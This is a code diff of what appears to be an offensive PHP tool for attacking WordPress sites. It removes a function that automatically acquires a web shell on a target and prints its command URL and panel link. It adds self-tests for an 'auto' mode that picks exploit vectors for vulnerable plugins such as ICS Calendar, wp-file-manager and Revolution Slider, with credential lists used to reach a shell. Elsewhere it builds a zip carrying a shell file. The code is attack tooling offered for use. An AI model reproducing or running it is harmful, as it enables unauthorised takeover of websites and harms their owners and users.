@@ -256,25 +256,6 @@ function cmd_cmd(Http $h, array $opts) {
     record('cmd', ['cmd' => $opts['cmd'], 'cwd' => $opts['cwd'], 'shell' => $shellUrl, 'output' => $r['body']]);
 }
 
-function cmd_exploit(Http $h, array $opts) {
-    $recon = cmd_scan($h, $opts);
-    head('AUTO SHELL');
-    $shell = acquire_shell($h, $opts, $recon);
-    if (!$shell) { bad('shell belum dapat'); record('shell', null); exit(1); }
-    head('SHELL OK');
-    ok($shell['url'] . '  [' . $shell['type'] . ']');
-    $si = shell_quick_info($h, $shell['url']);
-    if ($si) {
-        say(col('   info : ', 'br'), shell_info_line($si), 'w');
-        record('shell_info', $si);
-    }
-    dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
-    $pkey = (string) ($shell['key'] ?? shell_state_key($h, $shell['url']));
-    dim('panel: ' . shell_url_action($shell['url'], 'panel', ['k' => $pkey]));
-    if ($si && (int) ($si['shell_version'] ?? 2) < 4) dim('upgrade ke shell v4: php bbhx.php -u ' . $h->base . ' upgrade');
-    record('shell', $shell);
-}
-
 /**
  * ICS Calendar <= 12.3.2 (fixed 12.4.0): unauth AJAX args injection.
  * Cari data-args key di halaman -> POST r34ics_ajax js_args[args][...] -> cek marker di judul kalender.
@@ -1160,6 +1141,31 @@ function cmd_selftest() {
         && has(ics_marker(), 'BBHX-ICS-');
     $okIcs ? ok('ics-calendar builder OK (versi <= 12.3.2 rentan / 12.4.0 aman, extract data-args hex, field js_args[args][...], marker)')
         : bad('ics-calendar builder: ' . json_encode([$icsKeys, $icsFields, ics_ver_vuln('12.3.2'), ics_ver_vuln('12.4.0')]));
+    // 6f) auto: plan vektor dari vuln_db, filter --only/--skip, deteksi vektor shell
+    $autoRecon = ['plugins' => [
+        'locateandfilter' => ['version' => '1.7'],
+        'ics-calendar'    => ['version' => '12.3.2'],
+        'wp-file-manager' => ['version' => '6.0'],
+    ], 'wp' => ['version' => '7.2']];
+    $autoHits = vuln_hits($autoRecon['plugins'], '7.2');
+    $planAll  = auto_plan($autoRecon, $autoHits, ['only' => null, 'skip' => null]);
+    $planOnly = auto_plan($autoRecon, $autoHits, ['only' => 'locateandfilter', 'skip' => null]);
+    $planIcs  = auto_plan($autoRecon, $autoHits, ['only' => 'ics-calendar', 'skip' => null]);
+    $planSkip = auto_plan($autoRecon, $autoHits, ['only' => null, 'skip' => 'ics-calendar,wp-file-manager']);
+    $en = function (array $plan) { $o = []; foreach ($plan as $p) if ($p['enabled']) $o[] = $p['slug']; return $o; };
+    $slugAll = array_map(function ($p) { return $p['slug']; }, $planAll);
+    $okAuto = in_array('locateandfilter', $slugAll, true) && in_array('ics-calendar', $slugAll, true) && in_array('wp-file-manager', $slugAll, true)
+        && $en($planOnly) === ['locateandfilter'] && $en($planIcs) === ['ics-calendar']
+        && $en($planSkip) === ['locateandfilter']
+        && auto_list_opt('a, b ,c,A') === ['a', 'b', 'c']
+        && auto_slug_allowed('wp2shell', ['only' => 'core', 'skip' => null]) && !auto_slug_allowed('wp2shell', ['only' => 'locateandfilter', 'skip' => null])
+        && auto_slug_allowed('locateandfilter', ['only' => null, 'skip' => 'ics-calendar'])
+        && auto_has_shell_vector($planOnly, ['users' => [], 'pass' => []]) === true
+        && auto_has_shell_vector($planIcs, ['users' => [], 'pass' => []]) === false
+        && auto_has_shell_vector($planIcs, ['users' => ['admin'], 'pass' => ['x']]) === true
+        && auto_vector_map()['ics-calendar']['kind'] === 'info' && auto_vector_map()['locateandfilter']['kind'] === 'shell';
+    $okAuto ? ok('auto plan OK (vektor vuln_db, filter --only/--skip, alias core/wp2shell, info-only vs shell vector)')
+        : bad('auto plan: ' . json_encode([$slugAll, $en($planOnly), $en($planIcs), $en($planSkip)]));
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
